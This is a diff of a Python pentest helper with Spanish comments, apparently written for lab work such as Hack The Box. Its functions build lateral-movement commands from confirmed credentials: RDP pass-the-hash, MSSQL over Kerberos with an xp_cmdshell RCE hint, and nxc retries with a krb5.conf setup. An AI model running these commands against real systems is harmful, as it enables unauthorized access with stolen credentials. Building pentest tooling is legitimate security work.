@@ -1566,12 +1566,17 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
     if np == "ssh":
         return f"ssh {u}@{ip}" + (f" -p {port}" if port and port != 22 else "") + "   # sesión SSH con la credencial confirmada → enumera privesc (sudo -l/SUID)"
     if np == "rdp":
-        return f"xfreerdp /u:{uq} /p:{sec} /v:{ip}" + (f":{port}" if port and port != 3389 else "") + " +clipboard /cert:ignore   # escritorio remoto con la credencial confirmada"
+        # pass-the-hash en xfreerdp es '/pth:<NT>' (no '/p::<hash>', que se manda como contraseña literal)
+        _rdp_auth = f"/pth:{hv}" if is_hash else f"/p:{sec}"
+        return f"xfreerdp /u:{uq} {_rdp_auth} /v:{ip}" + (f":{port}" if port and port != 3389 else "") + " +clipboard /cert:ignore   # escritorio remoto con la credencial confirmada"
     if np == "ftp":
         return f"ftp {ip}" + (f" {port}" if port and port != 21 else "") + f"   # login {u}: revisa/descarga ficheros (get), y prueba subida (put) si el server lo permite"
     if np == "mssql":
         if use_krb:
-            return (f"impacket-mssqlclient -k {uq}@{ip}" + (f" -port {port}" if port and port != 1433 else "")
+            _mdom = domain or "DOMINIO"
+            _mtgt = dc_host or ip
+            return (f"impacket-mssqlclient -k {_mdom}/{uq}@{_mtgt}" + (f" -dc-ip {ip}" if dc_host else "")
+                    + (f" -port {port}" if port and port != 1433 else "")
                     + "   # Kerberos (NTLM restringido en el DC) — pide el TGT con la MISMA contraseña, usa el krb5.conf propio")
         return f"impacket-mssqlclient {uq}:{_url_sec(secret)}@{ip}" + (f" -port {port}" if port and port != 1433 else "") + "   # -> enable_xp_cmdshell; xp_cmdshell 'whoami' (RCE si eres sysadmin)"
     if np == "mysql":
@@ -1586,7 +1591,8 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
         return f"{'vncviewer' if np == 'vnc' else np} {ip}" + (f" {port}" if port else "") + "   # conecta con la credencial confirmada"
     # genérico (protocolo sin forma dedicada): deja claro el par y el servicio
     auth = f"-H {hv}" if is_hash else f"-p {sec}"
-    return f"nxc {np} {ip} -u {uq} {auth} --continue-on-success   # credencial confirmada: úsala/enumera por {np.upper()}"
+    _gkrb = " -k" if use_krb else ""
+    return f"nxc {np} {ip} -u {uq} {auth}{_gkrb} --continue-on-success   # credencial confirmada: úsala/enumera por {np.upper()}"
 
 
 def _mask_out(text, secret):
@@ -3910,15 +3916,14 @@ def _nxc_kerberos_retry_cmd(nxc, np, ip, user, secret, is_hash, domain):
         "STATUS_NOT_SUPPORTED con NTLM puede significar NTLM restringido/deshabilitado en el DC "
         "('Network security: Restrict NTLM'), NO credencial inválida — reintenta por Kerberos "
         "(confirmado en vivo, HTB Voleur; la IP sola como target YA vale una vez hecho esto): "
-        f"echo '{ip} {fqdn} {dom}' | sudo tee -a /etc/hosts   # por si el DNS no resuelve {fqdn}\n"
-        "&& sudo tee /etc/krb5.conf > /dev/null <<KRB5EOF\n"
+        f"echo '{ip} {fqdn} {dom}' | sudo tee -a /etc/hosts &&   # por si el DNS no resuelve {fqdn}\n"
+        f"sudo tee /etc/krb5.conf > /dev/null <<KRB5EOF && sudo ntpdate {ip} &&"
+        f" {nxc} {np} {ip} -u {shlex.quote(user)} {auth} -k\n"
         f"[libdefaults]\n    default_realm = {realm}\n    dns_lookup_realm = false\n"
         "    dns_lookup_kdc = false\n\n"
         f"[realms]\n    {realm} = {{\n        kdc = {fqdn}\n        admin_server = {fqdn}\n    }}\n\n"
         f"[domain_realm]\n    .{dom} = {realm}\n    {dom} = {realm}\n"
-        "KRB5EOF\n"
-        f"&& sudo ntpdate {ip}\n"
-        f"&& {nxc} {np} {ip} -u {shlex.quote(user)} {auth} -k")
+        "KRB5EOF")
 
 
 def _krb5_conf_content(domain, ip, dc_host=None):
